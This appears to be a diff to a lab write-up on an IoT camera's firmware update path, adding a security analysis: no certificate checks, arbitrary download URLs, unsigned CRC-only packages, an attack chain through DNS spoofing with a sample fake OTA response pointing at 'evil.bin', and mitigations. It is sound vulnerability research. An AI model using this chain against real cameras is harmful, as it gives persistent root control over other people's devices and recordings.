@@ -879,7 +879,89 @@ the lab.
 | bootinfo patch | If the blob lacks `root=/dev/mtdblock`, the record fails with `find bootinfo failed`, no slot flip occurs, LEDs show `0x0E` — safe, no reboot loop. |
 | Flash time | ~2.5 MB rootfs over 64 KiB `pwrite`+`fsync` chunks takes tens of seconds. A power loss during `rootfs`/`boot` corrupts only the inactive bank, so the flag stays on the old bank. The unsafe windows are `boot0` and the XR806 transfer. |
 
-## 10. Remaining unknowns
+## 10. Trust model: DNS spoofing and arbitrary firmware sources
+
+**Short answer: yes.** On this camera, whoever can answer the update API or the
+command channel controls the firmware. No vendor signing key and no valid TLS
+certificate are required.
+
+### 10.1 Why it works
+
+1. **No certificate verification.** The camera's mbedtls client uses
+   `MBEDTLS_SSL_VERIFY_NONE`. A spoofed `api.v2.gdxp.com` can present any
+   certificate; a plain-HTTP endpoint is also accepted.
+
+2. **The download URL is arbitrary.** `/device_ota_latest/<udid>` returns
+   `content.download_url`, and the camera simply `GET`s it. There is no host
+   allowlist and no “must be the same server” check, so the URL can point at any
+   host the camera can reach:
+
+   ```json
+   {"resultCode":0,"content":{
+     "download_url":"http://192.168.1.50/evil.bin",
+     "mcu_ver":"1.0.0","firmware_ver":"1.0.1"}}
+   ```
+
+3. **The package is unsigned.** The container is only
+   `{type, length, crc32}` records. CRC-32 detects corruption, not tampering —
+   an attacker computes the correct CRC for their own payload. There is no
+   RSA/x509 signature, no md5/sha and no vendor key.
+
+4. **No version or rollback check.** Any package is accepted, including a
+   downgrade or a modified rootfs.
+
+### 10.2 Attack chain
+
+```text
+DNS spoof api.v2.gdxp.com (or control the configured web_server_url)
+   -> fake /device_ota_latest response with attacker download_url
+   -> camera downloads the attacker's record container
+   -> fua_ota_upgrade writes it; CRC check only covers the attacker's bytes
+   -> camera reboots into attacker firmware
+```
+
+The download host does not have to be the vendor, and it does not need a valid
+TLS certificate.
+
+### 10.3 Trigger conditions
+
+- **Boot path:** the camera polls during boot. A DNS spoof at boot is enough;
+  the camera downloads and flashes on that boot. This path has no battery
+  check.
+- **Live path:** control of the 8891 command channel allows a
+  `what:131095` push with the URL. This path requires battery ≥ 10 %
+  (otherwise state 19 and no update).
+- **USB factory tool:** physical access, separate from the network.
+
+Constraints: `resultCode` must be 0, all three `content` keys must be present,
+and the URL must stay under 128 characters.
+
+### 10.4 Impact
+
+`ciapp` runs as root, so a malicious package is persistent root code execution:
+it can rewrite `rootfs`, `boot`, `bootinfo` or even `boot0`, survive reboots,
+read recordings and pivot on the LAN.
+
+A badly built package can brick the camera — `boot0` is a single copy with no
+A/B — but a well-formed rootfs/boot package is enough for persistence.
+
+### 10.5 This is already how the lab works
+
+The local setup does exactly this deliberately: `/etc/hosts` on the camera maps
+all vendor hostnames to `192.168.1.239`, and the camera pulls from the local
+backend. The camera cannot tell the difference because it never verifies who is
+answering.
+
+### 10.6 Mitigations
+
+- **Camera side (not present in this firmware):** certificate pinning, signed
+  OTA packages, `download_url` host allowlisting, anti-rollback.
+- **Network side:** DNS/DHCP/ARP security, an isolated IoT VLAN, and an egress
+  allowlist for the camera.
+- **Detection:** monitor DNS queries for the vendor domains, TLS connections to
+  unexpected IPs, and unexpected `/device_ota_latest` responses.
+
+## 11. Remaining unknowns
 
 - **No real vendor OTA package** has been captured, so the exact partition
   payloads (uncompressed boot0/boot/rootfs images) are not available; the
@@ -897,7 +979,7 @@ the lab.
 
 ---
 
-## 11. Suggested next steps
+## 12. Suggested next steps
 
 1. Implement §7.2 first (camera poll + media URL) and verify with a **safe
    dummy**: a 12-byte record header with an unknown type and a small length.
